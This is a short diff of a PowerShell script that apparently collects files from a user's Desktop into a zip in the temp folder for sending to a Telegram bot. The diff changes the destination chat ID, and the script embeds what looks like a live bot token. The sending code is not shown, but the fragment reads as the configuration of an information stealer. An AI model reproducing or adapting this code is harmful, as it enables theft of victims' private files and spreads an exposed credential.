@@ -1,5 +1,5 @@
 $botToken = "8877772599:AAFQ8wgWq7kAkkdtZ8Vrsbv6Qyw2TOk3p8Q"
-$chatId = "1305444932"
+$chatId = "8449047442"
 $out = "$env:TEMP\dump.zip"
 $paths = @(
   "$env:USERPROFILE\Desktop\test*"
